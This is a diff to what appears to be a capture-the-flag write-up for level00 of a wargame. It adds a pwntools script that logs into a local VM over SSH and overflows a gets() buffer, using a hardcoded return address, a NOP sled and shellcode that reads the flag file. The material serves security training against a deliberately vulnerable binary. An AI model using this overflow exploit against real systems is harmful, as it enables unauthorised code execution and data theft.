@@ -39,16 +39,30 @@
 
 ## 3. Exploit
 
+Delivery is **pwntools + SSH, single-shot**: the script runs on the attacker, connects to
+the VM (`ssh(host='localhost', port=4242)`) and runs the target with `shell.process`.
+ASLR is off, so the stack address is fixed — found once by scanning, then **hardcoded**
+(`RET_ADDR = 0x7fffffffef00`, i.e. `[stack] end − 0x100`).
+
 ```python
-# Constraint: gets() stops at newline, so no 0x0a in shellcode/address.
-#             (0x00 is harmless — gets does not stop on NUL.)
-payload = b"\x90"*88 + struct.pack("<Q", ret) + b"\x90"*512 + SC + b"\n"
-#          └ padding(88) ┘   └ return addr ┘   └ NOP sled ┘  └shellcode┘
+from pwn import *
+context.clear(arch='amd64', os='linux')
+
+SHELLCODE = (b"\xeb\x15\x5f\x48\x8d\x77\x09..."   # execve("/bin/cat", "/home/flag00/.pass")
+             ...)
+PAD, RET_ADDR = 88, 0x7fffffffef00    # fixed stack addr landing in the NOP sled (ASLR off)
+
+shell = ssh(host='localhost', user='level00', port=4242, password='level00')
+io = shell.process(['/home/level00/case'], env={})    # env={} to match the measured layout
+
+payload = b'\x90'*PAD + p64(RET_ADDR) + b'\x90'*0x200 + SHELLCODE
+io.sendline(payload)                  # gets() overflow: RIP lands in the sled -> shellcode
+print(io.recvall(timeout=2).decode(errors='replace'))    # /bin/cat prints the flag
 ```
 
-- Point the return address at the NOP sled laid down afterward → wherever we land in the sled, we slide to the shellcode.
-- **Address resolution**: run the child with `env={}` (empty environment) to fix the stack layout →
-  scan downward over a narrow range (top-0x100 ~ -0x3000) from the end of `[stack]` in `/proc/self/maps`.
+- Constraint: `gets()` stops at newline, so no `0x0a` in the address/shellcode (`0x00` is harmless — `gets` does not stop on NUL).
+- The return address points into the NOP sled → wherever we land, we slide into the shellcode.
+- Run it via `resources/run.sh` (local runner); `run_all.sh` chains all 16 levels.
 
 **Shellcode** `execve("/bin/cat", ["/bin/cat","/home/flag00/.pass"], NULL)` (NUL-free):
 
